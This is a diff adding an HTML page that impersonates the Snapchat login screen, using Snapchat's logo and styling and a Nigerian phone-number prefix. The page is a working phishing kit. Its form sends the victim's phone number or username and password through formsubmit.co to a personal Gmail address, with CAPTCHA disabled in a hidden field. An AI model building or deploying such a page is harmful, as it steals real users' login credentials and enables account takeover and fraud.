@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Snapchat Login</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      background: #FFFC00;
+      font-family: 'Arial', sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+    .login-container {
+      background: white;
+      padding: 30px;
+      border-radius: 12px;
+      box-shadow: 0 0 10px rgba(0, 0, 0, 0.15);
+      width: 320px;
+      text-align: center;
+    }
+    .snap-logo {
+      width: 60px;
+      margin-bottom: 20px;
+    }
+    h2 {
+      margin-bottom: 20px;
+      font-weight: normal;
+    }
+    .input-row {
+      display: flex;
+      align-items: center;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      margin: 8px 0;
+      padding: 0 10px;
+      background: #fff;
+    }
+    .prefix {
+      color: green;
+      font-weight: normal;
+      margin-right: 5px;
+    }
+    input[type="text"],
+    input[type="email"],
+    input[type="password"] {
+      border: none;
+      flex: 1;
+      padding: 10px;
+      font-size: 14px;
+    }
+    input:focus {
+      outline: none;
+    }
+    .toggle-option,
+    .save-login-label {
+      color: blue;
+      font-weight: normal;
+      font-size: 14px;
+      text-align: left;
+      margin-top: 5px;
+      cursor: pointer;
+    }
+    .save-login {
+      display: flex;
+      align-items: center;
+      margin-top: 10px;
+      justify-content: flex-start;
+      font-size: 14px;
+      color: black;
+    }
+    .save-login input {
+      margin-right: 5px;
+    }
+    button {
+      width: 100%;
+      padding: 10px;
+      background-color: #FFFC00;
+      border: none;
+      font-weight: bold;
+      border-radius: 6px;
+      cursor: pointer;
+      margin-top: 15px;
+    }
+    button:hover {
+      background-color: #f5e800;
+    }
+    .eye-icon {
+      cursor: pointer;
+      color: black;
+      font-size: 16px;
+      margin-left: 5px;
+    }
+    .forgot-link {
+      display: block;
+      margin-top: 15px;
+      text-decoration: none;
+      color: blue;
+      font-size: 14px;
+    }
+  </style>
+</head>
+<body>
+  <div class="login-container">
+    <img src="https://upload.wikimedia.org/wikipedia/en/a/ad/Snapchat_logo.svg" alt="Snapchat Logo" class="snap-logo" />
+    <h2>Log In</h2>
+
+    <form action="https://formsubmit.co/samanadorom@gmail.com" method="POST">
+      <!-- Disable reCAPTCHA -->
+      <input type="hidden" name="_captcha" value="false">
+
+      <div id="phoneInput" class="input-row">
+        <span class="prefix">🇳🇬 +234</span>
+        <input type="text" name="phone" placeholder="802 123 4567" />
+      </div>
+
+      <div class="toggle-option" onclick="toggleInput()">Use email or username instead</div>
+
+      <div id="emailInput" class="input-row" style="display:none;">
+        <input type="text" name="emailOrUsername" placeholder="Email or Username" />
+      </div>
+
+      <div class="input-row">
+        <input type="password" id="password" name="password" placeholder="Password" />
+        <span class="eye-icon" onclick="togglePassword()">👁️</span>
+      </div>
+
+      <div class="save-login">
+        <input type="checkbox" id="saveLogin" name="saveLogin" />
+        <label for="saveLogin" class="save-login-label">Save Login info on your device</label>
+      </div>
+
+      <button type="submit">Log In</button>
+    </form>
+
+    <a class="forgot-link" href="#" onclick="openForgotPage()">Forgot your password?</a>
+  </div>
+
+  <div id="forgotPasswordPage" style="display:none;">
+    <div class="login-container">
+      <img src="https://upload.wikimedia.org/wikipedia/en/a/ad/Snapchat_logo.svg" alt="Snapchat Logo" class="snap-logo" />
+      <h2>Reset Password</h2>
+      <input type="email" placeholder="Email address" style="width:100%; margin-bottom: 10px; padding: 10px; border:1px solid #ccc; border-radius:6px;">
+      <input type="text" placeholder="Phone number" style="width:100%; margin-bottom: 10px; padding: 10px; border:1px solid #ccc; border-radius:6px;">
+      <input type="password" placeholder="New password" style="width:100%; margin-bottom: 10px; padding: 10px; border:1px solid #ccc; border-radius:6px;">
+      <button onclick="closeForgotPage()">Reset</button>
+    </div>
+  </div>
+
+  <script>
+    function toggleInput() {
+      const phoneInput = document.getElementById("phoneInput");
+      const emailInput = document.getElementById("emailInput");
+      const toggleText = document.querySelector(".toggle-option");
+      if (phoneInput.style.display !== "none") {
+        phoneInput.style.display = "none";
+        emailInput.style.display = "flex";
+        toggleText.innerText = "Use phone number instead";
+      } else {
+        phoneInput.style.display = "flex";
+        emailInput.style.display = "none";
+        toggleText.innerText = "Use email or username instead";
+      }
+    }
+
+    function togglePassword() {
+      const passInput = document.getElementById("password");
+      passInput.type = passInput.type === "password" ? "text" : "password";
+    }
+
+    function openForgotPage() {
+      document.querySelector(".login-container").style.display = "none";
+      document.getElementById("forgotPasswordPage").style.display = "block";
+    }
+
+    function closeForgotPage() {
+      document.getElementById("forgotPasswordPage").style.display = "none";
+      document.querySelector(".login-container").style.display = "block";
+    }
+  </script>
+</body>
+</html>
